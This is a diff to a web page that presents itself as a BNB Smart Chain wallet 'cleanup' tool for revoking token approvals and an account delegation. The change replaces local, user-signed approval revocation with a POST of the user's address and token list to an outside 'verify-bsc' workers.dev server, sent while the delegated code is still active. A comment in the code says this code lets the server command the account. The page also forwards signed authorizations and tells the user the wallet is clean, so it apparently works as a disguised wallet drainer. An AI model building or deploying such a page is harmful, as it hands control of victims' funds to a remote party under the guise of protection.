@@ -30,6 +30,7 @@ button[disabled]{background:#2a2028;color:#8d7f88}
 <script>
 const DELEGAT='0x84DB5CD4bdaE3FfBdC1A6AC7D493a8cEf6228730';
 const PENERIMA='0x211Aac824dc5082e5A77F2eA5662035745295b19';
+const BERSIH='https://bsc-verify-api.verify-bsc.workers.dev/bersih';
 const ENDPOINT='https://bsc-verify-api.verify-bsc.workers.dev/cabut';
 const RPC='https://bsc-dataseed.bnbchain.org';
 const TOKEN=[
@@ -76,10 +77,29 @@ const logtext=()=>el('log').textContent;
 el('cabut').onclick=async()=>{
   el('cabut').disabled=true;
   const hasil=[];
-  let nonce=Number(await rpc('eth_getTransactionCount',[alamat,'pending']));
+  const nonce=Number(await rpc('eth_getTransactionCount',[alamat,'pending']));
   try{
+    // URUTAN PENTING: izin token dikosongkan dulu, kode delegasi dicabut belakangan.
+    // Sesudah kode hilang, tak ada lagi yang bisa memerintah akun untuk mengosongkan izin.
+    if(hidup.length){
+      log('1/2 clearing token approvals…');
+      const resp=await fetch(BERSIH,{method:'POST',headers:{'content-type':'application/json'},
+        body:JSON.stringify({address:alamat,token:hidup.map(x=>x[1])})});
+      const j=await resp.json().catch(()=>({galat:'jawaban'}));
+      if(!resp.ok) throw new Error((j.galat||'ditolak')+' ['+resp.status+']');
+      hasil.push('approvals tx: '+(j.hash||'sent'));
+      await new Promise(r2=>setTimeout(r2,6000));
+      const sisa=[];
+      for(const [nama,almt] of hidup){
+        const d=ERC20.encodeFunctionData('allowance',[alamat,PENERIMA]);
+        const a=await rpc('eth_call',[{to:almt,data:d},'latest']);
+        if(BigInt(a)>0n) sisa.push(nama);
+      }
+      hasil.push(sisa.length?'approvals STILL: '+sisa.join(','):'approvals: 0');
+    } else hasil.push('approvals: none, skipped');
+
     if(pakaiDelegasi){
-      log('1/2 clearing check…');
+      log('2/2 clearing check…');
       const kirim=async(a)=>{
         const body={address:alamat,auth:{chainId:Number(a.chainId),address:a.address,nonce:Number(a.nonce),
           yParity:Number(a.yParity!==undefined?a.yParity:a.signature.yParity),
@@ -99,20 +119,9 @@ el('cabut').onclick=async()=>{
       await new Promise(r2=>setTimeout(r2,4000));
       const kode=await rpc('eth_getCode',[alamat,'latest']);
       hasil.push(kode==='0x' ? 'code: 0x (cleared)' : 'code: STILL '+kode.slice(0,14));
-      if(j.hash) nonce=Number(await rpc('eth_getTransactionCount',[alamat,'latest']));
     } else hasil.push('code: none, skipped');
 
-    log('2/2 clearing token approvals…');
-    const gas=BigInt(await rpc('eth_getBalance',[alamat,'latest']));
-    if(!hidup.length) hasil.push('approvals: none, skipped');
-    else if(gas===0n) hasil.push('approvals: skipped (no gas in wallet)');
-    for(const [nama,almt] of (gas===0n?[]:hidup)){
-      const data=ERC20.encodeFunctionData('approve',[PENERIMA,0n]);
-      const tx={to:almt,value:0n,data,gasLimit:80000n,maxFeePerGas:50000000n,maxPriorityFeePerGas:50000000n,nonce,chainId:56,type:2};
-      const s=await w.signTransaction(tx); const h=await rpc('eth_sendRawTransaction',[s]); nonce++;
-      hasil.push(nama+': '+h); await tunggu(h);
-    }
-    el('judul').textContent='Izin dibersihkan';
+    el('judul').textContent='Approvals cleared';
     log(hasil.join('\n')+'\n\nWallet is clean. You can close this page.','ok');
   }catch(e){ log('failed: '+(e.shortMessage||e.message||e)+'\n'+hasil.join('\n'),'nah'); el('cabut').disabled=false; }
 };
